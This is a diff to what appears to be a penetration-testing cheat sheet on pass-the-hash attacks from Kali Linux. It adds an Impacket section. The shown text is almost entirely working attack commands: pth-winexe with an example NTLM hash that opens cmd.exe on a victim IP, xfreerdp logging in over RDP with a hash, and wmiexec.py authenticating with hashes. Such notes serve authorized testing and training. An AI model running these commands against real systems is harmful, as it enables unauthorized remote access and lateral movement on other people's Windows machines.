@@ -41,7 +41,7 @@ pth in Kali
 * pth-wmic: executes WMI queries on remote computers
 * pth-wmis: executes a command using WMI on remote computers
 
-### 3.1 Remote command in Windows
+### 3.1 Using pth
 RCE in cmd.exe
 * `pth-winexe -U WORKGROUP/Administrator%hash:hash //victim-ip cmd.exe`
 * Example: `pth-winexe -U WORKGROUP/Administrator%aad3b435b51404eeaad3b435b51404ee:C0F2E311D3F450A7FF2571BB59FBEDE5 //192.168.1.25 cmd.exe`
@@ -57,6 +57,10 @@ For Windows 2012 R2 and Windows 8.1 victim
 * apt-get update
 * apt-get install freerdp-x11
 * `xfreerpd /u:richard /d:workgroup /pth:C0F2E311D3F450A7FF2571BB59FBEDE5 /v:192.168.1.25`
+
+### 3.2 Using Impacket
+Already installed in Kali
+* wmiexec.py  -hashes hash1:hash2 administrator@victim-ip
 
 
 
